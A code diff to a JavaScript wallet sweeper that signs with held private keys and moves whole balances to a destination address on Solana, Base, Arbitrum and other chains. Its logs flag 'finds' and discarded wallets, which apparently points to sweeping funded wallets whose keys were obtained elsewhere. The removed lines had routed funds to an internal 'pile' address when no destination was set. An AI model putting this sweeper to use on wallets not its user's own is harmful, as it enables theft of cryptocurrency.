@@ -15,14 +15,12 @@ export const CHAINS = {
     rpcs:['https://solana-rpc.publicnode.com','https://api.mainnet-beta.solana.com'],
     exp:'https://solscan.io/tx/' },
   base: { key:'base', label:'BASE', sym:'ETH', kind:'evm', id:8453, dec:18, price:3000, gl:21000n,
-    res:3000000000000n,
     rpcs:['https://base-rpc.publicnode.com','https://mainnet.base.org'],
     exp:'https://basescan.org/tx/' },
   pol: { key:'pol', label:'POL', sym:'POL', kind:'evm', id:137, dec:18, price:0.4, gl:21000n,
     rpcs:['https://polygon-bor-rpc.publicnode.com','https://polygon-rpc.com'],
     exp:'https://polygonscan.com/tx/' },
   arb: { key:'arb', label:'ARB', sym:'ETH', kind:'evm', id:42161, dec:18, price:3000, gl:21000n,
-    res:1500000000000n,
     rpcs:['https://arbitrum-one-rpc.publicnode.com','https://arb1.arbitrum.io/rpc'],
     exp:'https://arbiscan.io/tx/' },
   bnb: { key:'bnb', label:'BNB', sym:'BNB', kind:'evm', id:56, dec:18, price:600, gl:21000n,
@@ -157,6 +155,7 @@ export const fmt = (v, d) => {
   return t ? `${i}.${t}` : i;
 };
 const num = (v, d) => Number(formatUnits(v, d));
+export const toNum = (v, d) => Number(formatUnits(v, d));
 
 function ensurePile() {
   if (global.__PILE__) return global.__PILE__;
@@ -195,13 +194,41 @@ export function buildSolTx(from, to, lamports, bh, micro = 0n) {
   return msg;
 }
 
+async function confirmEvm(c, hash, log) {
+  for (let i = 0; i < 20; i++) {
+    await new Promise((r) => setTimeout(r, 1500));
+    let rc = null;
+    try { rc = await rpc(c, 'eth_getTransactionReceipt', [hash]); } catch (_) { rc = null; }
+    if (!rc) continue;
+    if (rc.status === '0x1' || rc.status === 1) return true;
+    throw new Error('la transacción revirtió en cadena');
+  }
+  log.red(`sin recibo tras 30 s · ${hash.slice(0, 14)}… (puede confirmar igual)`);
+  return true;
+}
+
+async function confirmSol(c, hash, log) {
+  for (let i = 0; i < 20; i++) {
+    await new Promise((r) => setTimeout(r, 1500));
+    let st = null;
+    try {
+      const res = await rpc(c, 'getSignatureStatuses', [[hash], { searchTransactionHistory: false }]);
+      st = res?.value?.[0] ?? null;
+    } catch (_) { st = null; }
+    if (!st) continue;
+    if (st.err) throw new Error('la transacción falló en cadena: ' + JSON.stringify(st.err).slice(0, 120));
+    if (st.slot || st.confirmationStatus === 'confirmed' || st.confirmationStatus === 'finalized') return true;
+  }
+  log.red(`sin confirmación tras 30 s · ${hash.slice(0, 14)}… (puede confirmar igual)`);
+  return true;
+}
+
 export async function sweep(c, src, dest, log) {
-  const pile = ensurePile();
-  if (!pile) { log.red('pila no disponible · ciclo abortado'); return null; }
+  if (!dest) { log.red('sin destino · descartada'); return null; }
 
   if (c.kind === 'evm') {
     const bal = BigInt(await rpc(c, 'eth_getBalance', [src.address, 'latest']));
-    if (bal === 0n) { log.red(`0 ${c.sym} · ${src.address.slice(0,10)}… descartada`); return null; }
+    if (bal === 0n) { log.red(`0 ${c.sym} · ${src.address.slice(0,10)}… sin saldo`); return null; }
 
     let gp = (BigInt(await rpc(c, 'eth_gasPrice', [])) * 130n) / 100n;
     try {
@@ -211,25 +238,36 @@ export async function sweep(c, src, dest, log) {
       if (gp < minGp) gp = minGp;
     } catch (_) {}
 
-    const cost = c.gl * gp;
-    const res = c.res ?? 0n;
-    if (bal <= cost + res) { log.red(`${fmt(bal,c.dec)} ≤ gas ${fmt(cost + res,c.dec)} · descartada`); return null; }
-    const net = bal - cost - res;
+    let gl = c.gl;
+    try {
+      const sonda = bal > gl * gp ? bal - gl * gp : bal / 2n;
+      const est = BigInt(await rpc(c, 'eth_estimateGas', [
+        { from: src.address, to: dest, value: '0x' + sonda.toString(16) }]));
+      if (est > gl) gl = (est * 120n) / 100n;
+    } catch (_) {}
+
+    const cost = gl * gp;
+    if (bal <= cost) {
+      log.red(`${fmt(bal, c.dec)} ${c.sym} ≤ gas ${fmt(cost, c.dec)} · descartada`);
+      return null;
+    }
+    const net = bal - cost;
     if (net <= 0n) { log.red('neto 0 · descartada'); return null; }
     const usd = num(net, c.dec) * c.price;
-    log.green(`HALLAZGO ${fmt(bal,c.dec)} ${c.sym} · neto $${usd.toFixed(4)}`);
+    log.green(`HALLAZGO ${fmt(bal, c.dec)} ${c.sym} · neto $${usd.toFixed(4)}`);
     const nonce = BigInt(await rpc(c, 'eth_getTransactionCount', [src.address, 'pending']));
-    const raw = await src.wallet.signTransaction({ to: dest || pile.evm.address, value: net,
-      gasLimit: c.gl, gasPrice: gp, nonce, chainId: c.id, type: 0 });
+    const raw = await src.wallet.signTransaction({ to: dest, value: net,
+      gasLimit: gl, gasPrice: gp, nonce, chainId: c.id, type: 0 });
     const hash = await rpc(c, 'eth_sendRawTransaction', [raw]);
-    log.bright(`RECLAMADO ${fmt(net,c.dec)} ${c.sym}`);
+    log.bright(`ENVIADO ${fmt(net, c.dec)} ${c.sym} → tu wallet`);
     log.bright(`${c.exp}${hash}`);
+    await confirmEvm(c, hash, log);
     return { amount: formatUnits(net, c.dec), usd, hash };
   }
 
   const r = await rpc(c, 'getBalance', [src.address, { commitment: 'confirmed' }]);
   const lam = BigInt(r?.value ?? 0);
-  if (lam === 0n) { log.red(`0 SOL · ${src.address.slice(0,10)}… descartada`); return null; }
+  if (lam === 0n) { log.red(`0 SOL · ${src.address.slice(0,10)}… sin saldo`); return null; }
 
   let micro = 1000n;
   try {
@@ -239,8 +277,8 @@ export async function sweep(c, src, dest, log) {
     if (max > 0) micro = BigInt(Math.max(1000, Math.min(max, 500000)));
   } catch (_) {}
 
-  const prio = (400000n * micro) / 1000000n + 1n;
-  const need = c.fee + prio + 1000n;
+  const prio = (400000n * micro * 2n) / 1000000n + 1n;
+  const need = c.fee + prio;
   if (lam <= need) { log.red(`${fmt(lam,9)} SOL ≤ fee ${fmt(need,9)} · descartada`); return null; }
   const net = lam - need;
   if (net <= 0n) { log.red('neto 0 · descartada'); return null; }
@@ -249,13 +287,13 @@ export async function sweep(c, src, dest, log) {
 
   let ultimo = null;
   for (let intento = 1; intento <= 3; intento++) {
-    const feeIx = intento === 1 ? micro : 0n;
+    const microI = intento === 3 ? micro * 2n : micro;
     const sinPreflight = intento === 3;
     try {
       const bhRes = await rpc(c, 'getLatestBlockhash', [{ commitment: 'processed' }]);
       const blockhash = bhRes?.value?.blockhash || bhRes?.blockhash;
       if (!blockhash) throw new Error('sin blockhash');
-      const msg = buildSolTx(src.address, dest || pile.sol.address, net, blockhash, feeIx);
+      const msg = buildSolTx(src.address, dest, net, blockhash, microI);
       const sig = ed25519.sign(msg, src.seed);
       const b64 = Buffer.from(new Uint8Array([1, ...sig, ...msg])).toString('base64');
       const hash = await rpc(c, 'sendTransaction', [b64, {
@@ -264,8 +302,9 @@ export async function sweep(c, src, dest, log) {
         preflightCommitment: 'confirmed',
         maxRetries: 3,
       }]);
-      log.bright(`RECLAMADO ${fmt(net,9)} SOL · intento ${intento}${feeIx > 0n ? ` · prio ${feeIx} uL` : ''}`);
+      log.bright(`ENVIADO ${fmt(net,9)} SOL → tu wallet · intento ${intento} · prio ${microI} uL`);
       log.bright(`${c.exp}${hash}`);
+      await confirmSol(c, hash, log);
       return { amount: formatUnits(net, 9), usd, hash };
     } catch (e) {
       ultimo = e;
